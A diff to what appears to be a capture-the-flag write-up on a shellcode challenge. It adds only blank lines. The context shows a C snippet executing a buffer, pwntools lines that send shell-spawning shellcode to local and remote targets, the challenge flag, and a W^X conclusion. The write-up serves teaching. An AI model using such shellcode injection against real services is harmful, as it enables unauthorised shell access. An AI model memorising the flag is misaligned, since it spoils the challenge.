@@ -35,6 +35,7 @@ checksec:
     ((<span class="k">void</span> (*)(<span class="k">void</span>))code)();
 }</code></pre>
 </div>
+
 The disassembly matches the source: one `mmap`, one `write` of the prompt, one
 `read` of at most 200 bytes, then an indirect call to the buffer.
 
@@ -86,6 +87,7 @@ io.recvuntil(b<span class="s">'&gt; '</span>)
 io.send(asm(shellcraft.sh()))
 io.interactive()</code></pre>
 </div>
+
 Against the remote service the same two lines follow `remote(host, port)`.
 
 ## 6. Final Exploit
@@ -139,6 +141,7 @@ io.send(asm(shellcraft.sh()))
 io.interactive()
 <span class="c">#NVR{br1ng_y0ur_0wn_c0d3_t0_sh3ll}</span></code></pre>
 </div>
+
 ## 7. Conclusion
 
 A direct illustration of the W^X principle. The binary grants write, read and
